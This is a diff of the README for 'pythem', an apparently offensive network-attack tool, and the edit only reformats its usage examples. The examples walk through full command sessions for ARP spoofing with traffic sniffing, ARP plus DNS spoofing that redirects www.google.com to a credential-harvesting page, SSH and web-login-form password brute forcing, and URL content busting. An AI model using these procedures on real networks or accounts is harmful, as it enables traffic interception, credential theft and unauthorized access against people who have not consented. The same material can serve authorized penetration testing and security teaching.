@@ -33,18 +33,18 @@ $sudo ./pythem <br/>
 
 - commands:
 
-pythem> set target<br/>
-[+] Enter the target(s): 192.168.1.8<br/>
-pythem> set interface<br/>
-[+] Enter the interface: wlan0<br/>
-pythem> set gateway<br/>
-[+] Enter the gateway: 192.168.1.1<br/>
-pythem> arpspoof start<br/>
-[+] Setting the packet forwarding.<br/>
-[+] Iptables redefined<br/>
-[+] ARP spoofing initialized.<br/>
-pythem> sniff<br/>
-[+] Enter the filter: port 80<br/>
+ - pythem> set target<br/>
+ - [+] Enter the target(s): 192.168.1.8<br/>
+ - pythem> set interface<br/>
+ - [+] Enter the interface: wlan0<br/>
+ - pythem> set gateway<br/>
+ - [+] Enter the gateway: 192.168.1.1<br/>
+ - pythem> arpspoof start<br/>
+ - [+] Setting the packet forwarding.<br/>
+ - [+] Iptables redefined<br/>
+ - [+] ARP spoofing initialized.<br/>
+ - pythem> sniff<br/>
+ - [+] Enter the filter: port 80<br/>
 
 #ARP+DNS spoof - fake page redirect to credential harvester
 
@@ -52,34 +52,34 @@ pythem> sniff<br/>
 
 - commands:
 
-pythem> set target<br/>
-[+] Enter the target(s): 192.168.0.0/24<br/>
-pythem> set interface<br/>
-[+] Enter the interface: wlan0<br/>
-pythem> set gateway<br/>
-[+] Enter the gateway: 192.168.0.1<br/>
-pythem> arpspoof start<br/>
-[+] Setting the packet forwarding.<br/>
-[+] Iptables redefined<br/>
-[+] ARP spoofing initialized.<br/>
-pythem> dnsspoof start<br/>
-[+] Domain to be spoofed: www.google.com<br/>
-[+] IP address to be redirected: 192.168.0.6<br/>
-[+] DNS spoofing initialized<br/>
-pythem> sniff<br/>
-[+] Enter the filter: dns<br/>
+ - pythem> set target<br/>
+ - [+] Enter the target(s): 192.168.0.0/24<br/>
+ - pythem> set interface<br/>
+ - [+] Enter the interface: wlan0<br/>
+ - pythem> set gateway<br/>
+ - [+] Enter the gateway: 192.168.0.1<br/>
+ - pythem> arpspoof start<br/>
+ - [+] Setting the packet forwarding.<br/>
+ - [+] Iptables redefined<br/>
+ - [+] ARP spoofing initialized.<br/>
+ - pythem> dnsspoof start<br/>
+ - [+] Domain to be spoofed: www.google.com<br/>
+ - [+] IP address to be redirected: 192.168.0.6<br/>
+ - [+] DNS spoofing initialized<br/>
+ - pythem> sniff<br/>
+ - [+] Enter the filter: dns<br/>
 
 #SSH Brute-Force attack
 
 - commands:
 
-pythem> service ssh start<br/>
-pythem> set target<br/> 
-[+] Enter the target(s): 127.0.0.1<br/>
-pythem> set file<br/>
-[+] Enter the path to the file: word.txt<br/>
-pythem> brute-force ssh<br/>
-[+] Enter the username to bruteforce: anon123<br/>
+ - pythem> service ssh start<br/>
+ - pythem> set target<br/> 
+ - [+] Enter the target(s): 127.0.0.1<br/>
+ - pythem> set file<br/>
+ - [+] Enter the path to the file: word.txt<br/>
+ - pythem> brute-force ssh<br/>
+ - [+] Enter the username to bruteforce: anon123<br/>
 
 # Web page formulary brute-force
 
@@ -88,25 +88,25 @@ pythem> brute-force ssh<br/>
 
 - commands:
 
-pythem> set target<br/>
-[+] Enter the target(s): http://127.0.0.1/<br/>
-pythem> set file<br/>
-[+] Enter the path to the file: word.txt<br/>
-pythem> brute-force webform<br/>
-[+] Brute-Form authentication initialized.<br/>
+ - pythem> set target<br/>
+ - [+] Enter the target(s): http://127.0.0.1/<br/>
+ - pythem> set file<br/>
+ - [+] Enter the path to the file: word.txt<br/>
+ - pythem> brute-force webform<br/>
+ - [+] Brute-Form authentication initialized.<br/>
 
-[+] Enter the input id of the username box: vSIS_USUARIOID<br/>
-[+] Enter the input id of the password box: vSIS_USUARIOSENHA<br/>
-[+] Enter the username to brute-force the formulary: root<br/>
+ - [+] Enter the input id of the username box: vSIS_USUARIOID<br/>
+ - [+] Enter the input id of the password box: vSIS_USUARIOSENHA<br/>
+ - [+] Enter the username to brute-force the formulary: root<br/>
 
 #URL content buster
 
 - commands:
 
-pythem> set target<br/>
-[+] Enter the target(s): http://testphp.vulnweb.com/index.php?id=<br/>
-pythem> set file<br/>
-[+] Enter the path to the file: 1a100.txt<br/>
-pythem> brute-force url<br/>
-[+] Content URL bruter initialized.<br/>
+ - pythem> set target<br/>
+ - [+] Enter the target(s): http://testphp.vulnweb.com/index.php?id=<br/>
+ - pythem> set file<br/>
+ - [+] Enter the path to the file: 1a100.txt<br/>
+ - pythem> brute-force url<br/>
+ - [+] Content URL bruter initialized.<br/>
 
